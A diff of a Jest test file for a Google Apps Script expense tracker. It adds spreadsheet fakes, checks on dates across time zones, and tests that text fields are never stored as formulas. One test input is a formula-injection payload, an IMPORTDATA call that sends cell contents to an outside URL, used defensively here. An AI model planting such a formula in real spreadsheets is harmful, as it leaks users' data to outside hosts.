@@ -2,23 +2,58 @@
 import fs from 'fs';
 import path from 'path';
 import vm from 'vm';
-import { normalizeType, isOpeningBalance } from './utils/helpers';
+import { normalizeType, isOpeningBalance, parseSheetDate } from './utils/helpers';
 
 const SOURCE = fs.readFileSync(path.join(__dirname, '..', 'apps-script', 'Code.gs'), 'utf8');
 const KEY = 'write-key-0123456789abcdef0123456789'; // WRITE_KEY
 const READ = 'read-key-0123456789abcdef01234567890';  // READ_KEY
 
-function fakeSheet(rows) {
+// What Google Sheets stores for a written value: a leading apostrophe marks plain text and is dropped, and text that
+// looks like a number becomes one. A leading "=", "+", "-" or "@" counts as a formula here: the worst case, in any spreadsheet app.
+// A cell formatted as "Plain text" ("@") keeps every character, the apostrophe too: also the worst case
+function stored(v, format) {
+  if (typeof v !== 'string' || format === '@') return v;
+  if (v.startsWith("'")) return v.slice(1);
+  if (/^[=+\-@]/.test(v)) return { formula: v };
+  return /^\d+$/.test(v) ? Number(v) : v;
+}
+
+// The day and time a clock in `tz` shows at the moment `d`
+const clock = (d, tz) => {
+  const p = Object.fromEntries(new Intl.DateTimeFormat('en-US', {
+    timeZone: tz, hourCycle: 'h23', year: 'numeric', month: '2-digit', day: '2-digit', hour: '2-digit', minute: '2-digit',
+  }).formatToParts(d).map(x => [x.type, x.value]));
+  return `${p.year}-${p.month}-${p.day} ${p.hour}:${p.minute}`;
+};
+// The moment a day starts in `tz`: what a date typed into a sheet with that time zone holds
+const midnight = (day, tz) => {
+  const wanted = Date.parse(`${day}T00:00Z`);
+  let t = wanted;
+  for (let i = 0; i < 3; i++) t += wanted - Date.parse(`${clock(new Date(t), tz).replace(' ', 'T')}Z`);
+  return t;
+};
+const localZone = () => new Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+// Apps Script's Utilities; `newDate` makes a Date of the script's own realm, so that its instanceof works
+const fakeUtilities = (newDate) => ({
+  parseDate: (s, tz, format) => { expect(format).toBe('yyyy-MM-dd'); return newDate(midnight(s, tz)); },
+  formatDate: (d, tz, format) => { expect(format).toBe('yyyy-MM-dd'); return clock(d, tz).slice(0, 10); },
+});
+
+// `zone` is the spreadsheet's time zone, `format` the number format its cells start with
+function fakeSheet(rows, { zone = localZone(), format = 'General' } = {}) {
   const data = rows.map(r => r.slice());
+  const formats = {};
   const width = () => Math.max(0, ...data.map(r => r.length));
   const range = (row, col, nr = 1, nc = 1) => ({
     getValues: () => Array.from({ length: nr }, (_, i) =>
       Array.from({ length: nc }, (_, j) => (data[row - 1 + i] || [])[col - 1 + j] ?? '')),
     setValues: (vals) => vals.forEach((v, i) => v.forEach((x, j) => {
       while (data.length < row + i) data.push([]);
-      data[row - 1 + i][col - 1 + j] = x;
+      data[row - 1 + i][col - 1 + j] = stored(x, formats[[row + i, col + j]] ?? format);
     })),
-    setValue: (x) => { while (data.length < row) data.push([]); data[row - 1][col - 1] = x; },
+    setValue: (x) => { while (data.length < row) data.push([]); data[row - 1][col - 1] = stored(x, formats[[row, col]] ?? format); },
+    setNumberFormat: (f) => { for (let i = 0; i < nr; i++) for (let j = 0; j < nc; j++) formats[[row + i, col + j]] = f; },
     copyTo: () => {},
   });
   return {
@@ -27,12 +62,13 @@ function fakeSheet(rows) {
     getLastColumn: width,
     getRange: range,
     getDataRange: () => range(1, 1, data.length, width()),
+    getParent: () => ({ getSpreadsheetTimeZone: () => zone }),
   };
 }
 
-function load(sheets, { keys = { READ_KEY: READ, WRITE_KEY: KEY } } = {}) {
+function load(sheets, { keys = { READ_KEY: READ, WRITE_KEY: KEY }, zone = localZone() } = {}) {
   const book = {
-    Records: fakeSheet([['Date', 'Description', 'Name', 'Amount', 'Transaction Type', 'Category', 'Account Name', 'To Account']]),
+    Records: fakeSheet([['Date', 'Description', 'Name', 'Amount', 'Transaction Type', 'Category', 'Account Name', 'To Account']], { zone }),
     Dropdowns: fakeSheet([
       // duplicate empty "Category", as in the real sheet
       ['Category', 'Bank Accounts', 'Friends', 'Category', 'Credit Category', 'Friend Category', 'Investment Category'],
@@ -43,10 +79,11 @@ function load(sheets, { keys = { READ_KEY: READ, WRITE_KEY: KEY } } = {}) {
   };
   const ctx = {
     SpreadsheetApp: {
-      getActiveSpreadsheet: () => ({ getSheetByName: n => book[n] || null }),
+      getActiveSpreadsheet: () => ({ getSheetByName: n => book[n] || null, getSpreadsheetTimeZone: () => zone }),
       CopyPasteType: { PASTE_DATA_VALIDATION: 1, PASTE_FORMAT: 2 },
       flush: () => {},
     },
+    Utilities: fakeUtilities(ms => newDate(ms)),
     PropertiesService: { getScriptProperties: () => ({ getProperty: (k) => keys[k] ?? null }) },
     LockService: { getScriptLock: () => ({ tryLock: () => true, releaseLock: () => {} }) },
     ContentService: {
@@ -56,9 +93,10 @@ function load(sheets, { keys = { READ_KEY: READ, WRITE_KEY: KEY } } = {}) {
   };
   vm.createContext(ctx);
   vm.runInContext(SOURCE, ctx);
+  const newDate = vm.runInContext('(ms) => new Date(ms)', ctx);
   const post = (fields) => ctx.doPost({ parameter: { key: KEY, ...fields } });
   const get = (params) => ctx.doGet({ parameter: { key: READ, ...params } });
-  return { book, post, get, ctx };
+  return { book, post, get, ctx, newDate };
 }
 
 const debit = { date: '2026-11-01', description: 'Lunch', amount: '1,250', transactionType: 'Debit', category: 'Trip', accountName: 'SBI' };
@@ -185,6 +223,33 @@ describe('Code.gs doPost', () => {
     expect(book.Records.data).toHaveLength(2);
   });
 
+  test.each(['=IMPORTDATA("https://example.com/?d="&A2)', '+1+1', '-lunch', '@home', "'quoted", '007'])(
+    'text fields are stored as typed, never as a formula or number: %s', (text) => {
+      const { book, post, get } = load({
+        Dropdowns: fakeSheet([
+          ['Category', 'Bank Accounts', 'Friends', 'Friend Category'],
+          ['', text, text, text],
+          ['', 'SBI', '', ''],
+        ]),
+      });
+      const owed = { ...debit, description: text, id: text, name: text, transactionType: 'Owed', category: text, accountName: text };
+      expect(post(owed)).toEqual({ success: true, row: 2 });
+      expect(post({ ...owed, id: 'b', transactionType: 'Transfer', accountName: 'SBI', toAccount: text })).toEqual({ success: true, row: 3 });
+      const [, first, second] = book.Records.data;
+      expect(first.slice(1, 9)).toEqual([text, text, 1250, 'Owed', text, text, '', text]);
+      expect(second[7]).toBe(text);
+      expect(get({}).Records[0]).toMatchObject({ Description: text, Amount: 1250 });
+      expect(post(owed)).toMatchObject({ duplicate: true, row: 2 });
+    });
+
+  test('in columns formatted as "Plain text" the apostrophe does not become part of the value', () => {
+    const headers = load().book.Records.data;
+    const { book, post } = load({ Records: fakeSheet(headers, { format: '@' }) });
+    expect(post(debit)).toEqual({ success: true, row: 2 });
+    expect(book.Records.data[0].slice(8)).toEqual(['ID', 'Entered At']);
+    expect(book.Records.data[1].slice(1, 7)).toEqual(['Lunch', '', 1250, 'Debit', 'Trip', 'SBI']);
+  });
+
   test('accepts a JSON body', () => {
     const { ctx } = load();
     const res = ctx.doPost({ parameter: { key: KEY }, postData: { type: 'application/json', contents: JSON.stringify(debit) } });
@@ -254,6 +319,54 @@ describe('Code.gs doGet', () => {
   });
 });
 
+describe('dates between the script and a browser in another time zone', () => {
+  // Jest gives tests a copy of process.env; only the real one changes the time zone
+  const env = vm.runInThisContext('process').env;
+  const original = env.TZ;
+  const useZone = (tz) => { if (tz === undefined) delete env.TZ; else env.TZ = tz; };
+  afterEach(() => useZone(original));
+
+  const zones = ['Asia/Kolkata', 'UTC', 'America/Los_Angeles', 'Pacific/Kiritimati'];
+  test.each(zones.flatMap(script => zones.map(browser => [script, browser])))('script in %s, browser in %s', (script, browser) => {
+    useZone(script);
+    const { post, get } = load();
+    post({ ...debit, date: '2026-12-01' });  // the dashboard and the current Shortcut
+    post({ ...debit, date: '12/01/2026' });  // an older Shortcut
+    const records = get({}).Records;
+    expect(records.map(r => r.Date)).toEqual(['2026-12-01', '2026-12-01']);
+    expect(records[0]['Entered At']).toMatch(/T.*Z$/); // a moment, not a day
+    useZone(browser);
+    expect(new Date(2026, 11, 1).getTimezoneOffset()).toBe({ 'Asia/Kolkata': -330, UTC: 0, 'America/Los_Angeles': 480, 'Pacific/Kiritimati': -840 }[browser]);
+    records.forEach(r => expect(parseSheetDate(r.Date)).toEqual({ month: 'Dec', day: 1, year: 2026 }));
+  });
+
+  test.each([
+    ['Asia/Kolkata', 'Asia/Kolkata'], ['Asia/Kolkata', 'Asia/Tokyo'], ['Asia/Kolkata', 'Australia/Sydney'],
+    ['Asia/Kolkata', 'Europe/London'], ['Asia/Kolkata', 'America/New_York'], ['America/New_York', 'Asia/Kolkata'],
+    ['Pacific/Kiritimati', 'Pacific/Pago_Pago'], // 25 hours apart: "today" is always a different day
+  ])('script in %s, spreadsheet in %s', (script, sheet) => {
+    useZone(script);
+    const { book, post, get, newDate } = load({}, { zone: sheet });
+    book.Records.data.push([newDate(midnight('2026-12-01', sheet)), 'typed by hand', '', 5, 'Debit', 'Trip', 'SBI', '']);
+    post({ ...debit, date: '2026-12-01' });
+    post({ ...debit, date: '12/01/2026' });
+    const before = clock(new Date(), sheet).slice(0, 10);
+    post({ ...debit, date: '' });
+    const after = clock(new Date(), sheet).slice(0, 10);
+    const today = get({}).Records[3].Date;
+    expect([before, after]).toContain(today);
+    expect(get({}).Records.map(r => r.Date)).toEqual(['2026-12-01', '2026-12-01', '2026-12-01', today]);
+    // what the cells show in the sheet
+    expect(book.Records.data.slice(1).map(r => clock(r[0], sheet)))
+      .toEqual(['2026-12-01 00:00', '2026-12-01 00:00', '2026-12-01 00:00', `${today} 00:00`]);
+  });
+
+  test('a script that has not been updated still works in its own time zone', () => {
+    useZone('Asia/Kolkata');
+    expect(parseSheetDate('2026-11-30T18:30:00.000Z')).toEqual({ month: 'Dec', day: 1, year: 2026 });
+  });
+});
+
 describe('type helpers', () => {
   test('old spellings map to new ones', () => {
     expect(normalizeType('Transferd')).toBe('Transfer');
@@ -269,7 +382,7 @@ describe('type helpers', () => {
 describe('Code.gs setup', () => {
   // A spreadsheet fake that records cell values; formatting calls are accepted and ignored.
   // `ui: false` behaves like running from the editor, where SpreadsheetApp.getUi() throws.
-  function loadBook({ props = {}, url = '', tabs = {}, ui = true } = {}) {
+  function loadBook({ props = {}, url = '', tabs = {}, ui = true, zone = localZone() } = {}) {
     const book = {};
     const shown = [];
     const toasts = [];
@@ -297,6 +410,7 @@ describe('Code.gs setup', () => {
     const ss = {
       getSheetByName: n => book[n] || null,
       insertSheet: n => makeSheet(n),
+      getSpreadsheetTimeZone: () => zone,
       getSheets: () => Object.values(book),
       deleteSheet: s => { delete book[s.name]; },
       getRange: () => ({}),
@@ -327,11 +441,12 @@ describe('Code.gs setup', () => {
         getProperty: k => props[k] ?? null,
         setProperties: o => Object.assign(props, o),
       }) },
-      Utilities: { getUuid: () => `0000000${++uuid}-aaaa-4bbb-8ccc-dddddddddddd` },
+      Utilities: { ...fakeUtilities(ms => newDate(ms)), getUuid: () => `0000000${++uuid}-aaaa-4bbb-8ccc-dddddddddddd` },
       ScriptApp: { getService: () => ({ getUrl: () => url }) },
     };
     vm.createContext(ctx);
     vm.runInContext(SOURCE, ctx);
+    const newDate = vm.runInContext('(ms) => new Date(ms)', ctx);
     return { ctx, book, props, shown, toasts };
   }
   const cell = (sheet, a1) => sheet.getRange(a1).getValue();
@@ -355,6 +470,23 @@ describe('Code.gs setup', () => {
 
     expect(shown).toHaveLength(1);
     expect(shown[0]).toMatchObject({ readKey: props.READ_KEY, writeKey: props.WRITE_KEY, keysOk: true, url: '', dashboardLink: '' });
+  });
+
+  test('the example rows show their own date in a spreadsheet with another time zone', () => {
+    const script = localZone();
+    const zone = script === 'Pacific/Kiritimati' ? 'Pacific/Pago_Pago' : 'Pacific/Kiritimati';
+    const { ctx, book } = loadBook({ zone });
+    ctx.setup();
+    expect(book.Records.data.slice(1).map(r => clock(r[0], zone))).toEqual(Array(4).fill('2026-11-01 00:00'));
+  });
+
+  test('set-up keeps the Instalments formulas, and its labels and amounts read back unchanged', () => {
+    const { ctx, book } = loadBook();
+    ctx.setup();
+    expect(book.Instalments.data[1]).toEqual(['Health insurance', { formula: '=F2/365' }, { formula: '=F2/12' }, { formula: '=F2/4' }, { formula: '=F2/2' }, 12000]);
+    expect(book.Dropdowns.data[1][0]).toBe('Rent & Housing');
+    expect(book.Setup.data[6][0]).toBe('1. Tabs and keys');
+    expect(book.Records.data[1][3]).toBe(25000);
   });
 
   test('run from the editor it shows a toast instead of the dialog', () => {
